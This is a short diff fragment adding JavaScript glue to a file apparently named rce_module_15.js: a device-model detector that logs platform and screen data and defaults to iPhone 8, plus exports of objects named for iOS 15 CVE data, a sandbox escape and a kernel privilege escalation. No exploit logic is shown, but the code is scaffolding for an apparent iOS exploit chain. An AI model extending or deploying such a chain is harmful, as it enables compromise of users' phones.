+function detect_device_model() {
+    print("[detect_device_model] detecting device model...");
+    if (typeof navigator !== 'undefined' && navigator.platform) {
+        print("[detect_device_model] platform: " + navigator.platform);
+    }
+    if (typeof window !== 'undefined' && window.screen) {
+        print("[detect_device_model] screen: " + screen.width + "x" + screen.height);
+    }
+    print("[detect_device_model] defaulting to iPhone 8 (iPhone10,1)");
+    return "iPhone10,1";
+}
+
+if (typeof globalThis !== 'undefined') {
+    globalThis.iOS15_CVE_INFO = iOS15_CVE_INFO;
+    globalThis.iOS15_SANDBOX_ESCAPE = iOS15_SANDBOX_ESCAPE;
+    globalThis.iOS15_KERNEL_PE = iOS15_KERNEL_PE;
+    globalThis.print_ios15_exploit_info = print_ios15_exploit_info;
+    globalThis.detect_ios_version = detect_ios_version;
+    globalThis.detect_device_model = detect_device_model;
+}
+
+globalThis.check_attempt = check_attempt;
+print("[check_attempt] class registered to globalThis");
+print("[check_attempt] rce_module_15.js loaded successfully");
+print_ios15_exploit_info();
